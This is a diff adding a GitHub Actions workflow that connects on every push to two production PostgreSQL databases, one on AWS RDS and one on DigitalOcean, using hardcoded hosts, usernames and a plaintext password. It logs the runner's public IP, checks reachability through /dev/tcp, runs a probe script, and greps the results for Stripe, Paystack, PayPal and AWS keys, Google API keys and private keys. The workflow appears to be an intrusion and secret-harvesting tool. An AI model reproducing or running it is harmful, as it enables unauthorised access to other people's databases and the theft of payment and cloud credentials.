@@ -1,0 +1,43 @@
+name: pg-prod-probe
+on:
+  push:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    env:
+      PG1_HOST: dvla-select-db-1.ctges46acler.eu-central-1.rds.amazonaws.com
+      PG1_PORT: "5432"
+      PG1_DB: postgres
+      PG1_USER: dvlaselectdb
+      PG1_PASS: 4FE72BVSLNWEECCGNVDIZV7PXE
+      PG2_HOST: queevr-postgresql-1-do-user-6518591-0.g.db.ondigitalocean.com
+      PG2_PORT: "25060"
+      PG2_DB: consumer_api
+      PG2_USER: doadmin
+    steps:
+      - uses: actions/checkout@v4
+      - name: 0 egress identity
+        run: |
+          date -u +%FT%TZ
+          for u in https://ifconfig.me/ip https://api.ipify.org; do curl -sS -m 15 "$u"; echo; done
+          curl -sS -m 15 https://ipinfo.io/json | tr -d '\n'; echo
+          getent ahostsv4 "$PG1_HOST" | head -3 || true
+          getent ahostsv4 "$PG2_HOST" | head -3 || true
+      - name: 1 install client
+        run: |
+          python3 -m pip install --quiet psycopg2-binary
+          sudo apt-get -qq update >/dev/null 2>&1 || true
+          sudo apt-get -qq install -y postgresql-client >/dev/null 2>&1 || true
+          psql --version || true
+      - name: 2 tcp reachability
+        run: |
+          for hp in "$PG1_HOST 5432" "$PG2_HOST 25060"; do set -- $hp; echo "== $1:$2"; timeout 12 bash -c "cat < /dev/null > /dev/tcp/$1/$2" && echo TCP_OK || echo TCP_FAIL; done
+      - name: 3 probe
+        run: python3 pgprobe.py 2>&1 | tee probe.out
+      - name: 4 wide grep summary
+        run: |
+          echo "=== WIDE PATTERN OVER WHOLE LOG ==="
+          grep -nEi 'sk_live_|sk_test_|paystack|stripe|hubtel|tazapay|flutterwave|razorpay|paypal|AWS_SECRET|PARTNER_KEY|HASHKEY|AKIA[0-9A-Z]{16}|AIzaSy|AQ\.Ab8R|BEGIN (RSA|PRIVATE)' probe.out | head -200 || true
